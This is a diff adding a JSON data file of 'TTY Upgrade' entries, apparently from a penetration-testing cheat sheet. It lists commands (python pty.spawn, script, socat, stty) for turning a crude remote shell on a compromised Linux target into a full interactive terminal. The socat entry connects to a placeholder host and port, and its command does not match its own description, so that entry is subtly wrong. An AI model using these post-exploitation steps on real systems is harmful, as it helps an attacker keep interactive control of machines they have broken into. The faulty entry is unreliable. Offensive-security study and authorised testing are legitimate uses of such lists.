@@ -1,0 +1,45 @@
+{
+  "category": "TTY Upgrade",
+  "entries": [
+    {
+      "id": "python-stty",
+      "binaries": ["python", "python3"],
+      "platform": ["linux"],
+      "description": "Classic full TTY upgrade. Step 1 on target, steps 2 to 4 after suspending with Ctrl-Z, then back with fg",
+      "commands": [
+        "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+        "Ctrl-Z then on your box: stty raw -echo; fg",
+        "export TERM=xterm",
+        "export SHELL=bash; stty rows 38 columns 116"
+      ]
+    },
+    {
+      "id": "script-pty",
+      "binaries": ["script"],
+      "platform": ["linux"],
+      "description": "script(1) PTY trick when python is missing",
+      "commands": [
+        "/usr/bin/script -qc /bin/bash /dev/null"
+      ]
+    },
+    {
+      "id": "socat-upgrade",
+      "binaries": ["socat"],
+      "platform": ["linux"],
+      "description": "Full TTY in one shot. Run the pty listener on your box first, no Ctrl-Z dance needed",
+      "commands": [
+        "socat file:`tty`,raw,echo=0 TCP:{IP}:{PORT}"
+      ]
+    },
+    {
+      "id": "stty-size",
+      "binaries": ["stty"],
+      "platform": ["linux"],
+      "description": "Get your local terminal size to pass to stty rows and columns",
+      "commands": [
+        "stty size",
+        "stty rows 38 columns 116"
+      ]
+    }
+  ]
+}
